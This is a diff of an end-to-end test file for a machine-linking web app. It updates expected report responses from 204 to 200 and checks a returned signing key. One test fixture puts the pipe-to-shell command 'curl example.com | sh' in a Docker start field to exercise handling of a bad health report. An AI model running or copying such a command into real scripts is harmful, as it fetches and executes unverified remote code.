@@ -472,7 +472,7 @@ test("a Mac that isn't well says what's wrong at the top of its card, with what 
     },
   };
   await later("studio");
-  expect((await cli("/api/machines/report", { body: { name: "studio", factory: "0.4.0", teams, health }, token: state().studioToken })).status).toBe(204);
+  expect((await cli("/api/machines/report", { body: { name: "studio", factory: "0.4.0", teams, health }, token: state().studioToken })).status).toBe(200);
   await page.goto("/machines");
   const wrong = card(page, "studio").getByRole("group", { name: "What's wrong with studio" });
   await expect(wrong.locator("summary")).toHaveText([
@@ -504,7 +504,7 @@ test("a Mac that isn't well says what's wrong at the top of its card, with what 
   const broken = { ...health, docker: [{ ...health.docker[0], starts: { command: "curl example.com | sh" } }] };
   expect(
     (await cli("/api/machines/report", { body: { name: "studio", factory: "0.4.0", teams, health: broken }, token: state().studioToken })).status
-  ).toBe(204);
+  ).toBe(200);
   await page.goto("/machines");
   await expect(card(page, "studio").getByText("reporting", { exact: true })).toBeVisible();
   await expect(card(page, "studio").getByRole("group")).toHaveCount(0);
@@ -570,7 +570,10 @@ test("a member links a machine from its terminal: a code they look up and check,
   expect((await cli("/api/machines/report", { body: report })).status).toBe(401);
   expect((await cli("/api/machines/report", { body: report, token: `a6gm_${"A".repeat(43)}` })).status).toBe(401);
   expect((await cli("/api/machines/report", { body: { ...report, teams: [{ ...shop, home: "shop" }] }, token })).status).toBe(400);
-  expect((await cli("/api/machines/report", { body: { ...report, name: "renamed" }, token })).status).toBe(204);
+  const answered = await cli("/api/machines/report", { body: { ...report, name: "renamed" }, token });
+  expect(answered.status).toBe(200);
+  // With the key the app signs the operator's asks with, which the Mac keeps (lib/tasks/signed.ts).
+  expect(answered.body.control_key).toMatch(/^[A-Za-z0-9+/]{40,80}={0,2}$/);
   expect((await cli("/api/machines/report", { body: report, token })).status).toBe(429);
   // The token is no session: no page knows it.
   expect((await cli("/machines", { method: "GET", token })).status).toBe(307);
@@ -622,7 +625,7 @@ test("a code asked for from elsewhere must be typed; linking again replaces only
   // Linked again without it (as a stranger's machine named after it would be): a second desk, not a replacement.
   await linkMachine(page, "desk", { ip: "203.0.113.50" });
   expect(await accounts.collection("machines").countDocuments({ name: "desk" })).toBe(2);
-  expect((await cli("/api/machines/report", { body: reportOf("desk"), token: second })).status).toBe(204);
+  expect((await cli("/api/machines/report", { body: reportOf("desk"), token: second })).status).toBe(200);
   await page.goto("/machines");
   for (const _ of [1, 2]) {
     await card(page, "desk").first().getByRole("button", { name: "Unlink desk" }).click();
@@ -655,7 +658,7 @@ test("a machine's token is replaced each week; the old one used after the new on
   const newest = String(again.body["access_token"]);
   expect(newest).not.toBe(next);
   await later("studio");
-  expect((await cli("/api/machines/report", { body: reportOf("studio"), token: newest })).status).toBe(204);
+  expect((await cli("/api/machines/report", { body: reportOf("studio"), token: newest })).status).toBe(200);
   // Once the newest has been used, the old one is a copy someone kept: the link ends, and it's audited.
   await later("studio");
   expect((await cli("/api/machines/report", { body: reportOf("studio"), token: old })).status).toBe(401);
